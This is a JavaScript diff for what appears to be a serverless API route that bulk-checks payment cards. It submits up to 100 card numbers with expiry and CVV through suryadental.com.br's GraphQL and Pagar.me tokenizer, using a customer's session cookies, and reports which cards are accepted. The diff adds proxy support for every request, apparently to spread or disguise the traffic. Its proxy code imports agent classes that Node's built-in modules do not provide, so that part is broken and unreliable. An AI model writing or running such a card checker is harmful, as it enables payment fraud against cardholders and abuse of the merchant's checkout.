@@ -1,5 +1,15 @@
 const SURYADENTAL_GRAPHQL_URL = 'https://www.suryadental.com.br/graphql'
 
+function parseProxyString(proxyStr) {
+  // Formato: host:porta:username:password
+  if (!proxyStr) return null
+  const parts = proxyStr.trim().split(':')
+  if (parts.length !== 4) return null
+  const [host, port, username, password] = parts
+  if (!host || !port || !username || !password) return null
+  return { host, port: parseInt(port), username, password }
+}
+
 function formatCookies(cookieObj) {
   return Object.entries(cookieObj)
     .map(([k, v]) => `${k}=${v}`)
@@ -24,8 +34,30 @@ function getBrowserHeaders(additionalHeaders = {}) {
   }
 }
 
-async function fetchJson(etapa, url, options) {
-  const res = await fetch(url, options)
+async function fetchJson(etapa, url, options, proxyConfig) {
+  let fetchOptions = { ...options }
+
+  if (proxyConfig) {
+    const proxyUrl = `http://${proxyConfig.username}:${proxyConfig.password}@${proxyConfig.host}:${proxyConfig.port}`
+
+    // Importa dinamicamente para uso em serverless
+    try {
+      const { HttpProxyAgent } = await import('http')
+      const { HttpsProxyAgent } = await import('https')
+
+      const isHttps = url.startsWith('https')
+      const Agent = isHttps ? HttpsProxyAgent : HttpProxyAgent
+
+      const proxyAgent = new Agent(proxyUrl)
+      fetchOptions.agent = proxyAgent
+
+      console.log(`📡 Usando proxy: ${proxyConfig.host}:${proxyConfig.port}`)
+    } catch (err) {
+      console.warn('⚠️ Proxy não disponível neste ambiente serverless')
+    }
+  }
+
+  const res = await fetch(url, fetchOptions)
   const text = await res.text()
   try {
     return JSON.parse(text)
@@ -36,7 +68,7 @@ async function fetchJson(etapa, url, options) {
   }
 }
 
-async function getTokenizerUrl(cookies) {
+async function getTokenizerUrl(cookies, proxyConfig) {
   const query = `query getPagarmeCardTokenizerUrl {
     getPagarmeCardTokenizerUrl
   }`
@@ -52,7 +84,7 @@ async function getTokenizerUrl(cookies) {
       }),
     },
     body: JSON.stringify({ query }),
-  })
+  }, proxyConfig)
 
   const url = data?.data?.getPagarmeCardTokenizerUrl
 
@@ -63,7 +95,7 @@ async function getTokenizerUrl(cookies) {
   return url
 }
 
-async function tokenizeCard(tokenizerUrl, numero, mes, ano, cvv) {
+async function tokenizeCard(tokenizerUrl, numero, mes, ano, cvv, proxyConfig) {
   const payload = {
     type: 'card',
     card: {
@@ -79,7 +111,7 @@ async function tokenizeCard(tokenizerUrl, numero, mes, ano, cvv) {
     method: 'POST',
     headers: { 'Content-Type': 'application/json' },
     body: JSON.stringify(payload),
-  })
+  }, proxyConfig)
 
   const cardHash = data?.id
 
@@ -90,7 +122,7 @@ async function tokenizeCard(tokenizerUrl, numero, mes, ano, cvv) {
   return cardHash
 }
 
-async function saveCustomerCard(cardHash, cookies) {
+async function saveCustomerCard(cardHash, cookies, proxyConfig) {
   const mutation = `mutation SaveCustomerCard($input: SaveCustomerCardInput!) {
     saveCustomerCard(input: $input) {
       success
@@ -122,7 +154,7 @@ async function saveCustomerCard(cardHash, cookies) {
         },
       },
     }),
-  })
+  }, proxyConfig)
 
   const result = data?.data?.saveCustomerCard
 
@@ -153,7 +185,7 @@ function validateCard(numero, mes, ano, cvv) {
   )
 }
 
-async function scanLine(linha, cookies) {
+async function scanLine(linha, cookies, proxyConfig) {
   const start = Date.now()
   const elapsed = () => Date.now() - start
 
@@ -174,9 +206,9 @@ async function scanLine(linha, cookies) {
       return { linha, status: 'ERROR', mensagem: 'Cartão inválido', tempo_ms: elapsed() }
     }
 
-    const tokenizerUrl = await getTokenizerUrl(cookies)
-    const cardHash = await tokenizeCard(tokenizerUrl, numero, mes, ano, cvv)
-    const { status, mensagem } = await saveCustomerCard(cardHash, cookies)
+    const tokenizerUrl = await getTokenizerUrl(cookies, proxyConfig)
+    const cardHash = await tokenizeCard(tokenizerUrl, numero, mes, ano, cvv, proxyConfig)
+    const { status, mensagem } = await saveCustomerCard(cardHash, cookies, proxyConfig)
 
     return { linha, status, mensagem, tempo_ms: elapsed() }
   } catch (err) {
@@ -194,7 +226,7 @@ export async function POST(request) {
     return Response.json({ error: 'JSON inválido' }, { status: 400 })
   }
 
-  const { cards, cookies } = body || {}
+  const { cards, cookies, proxy } = body || {}
 
   if (!cookies || typeof cookies !== 'object' || Array.isArray(cookies) || Object.keys(cookies).length === 0) {
     return Response.json(
@@ -215,7 +247,12 @@ export async function POST(request) {
     return Response.json({ error: 'Máximo 100 cartões por requisição' }, { status: 400 })
   }
 
-  const results = await Promise.all(cards.map(linha => scanLine(linha, cookies)))
+  const proxyConfig = proxy ? parseProxyString(proxy) : null
+  if (proxy && !proxyConfig) {
+    return Response.json({ error: 'Formato de proxy inválido. Use: host:porta:usuario:senha' }, { status: 400 })
+  }
+
+  const results = await Promise.all(cards.map(linha => scanLine(linha, cookies, proxyConfig)))
 
   return Response.json({ results })
 }
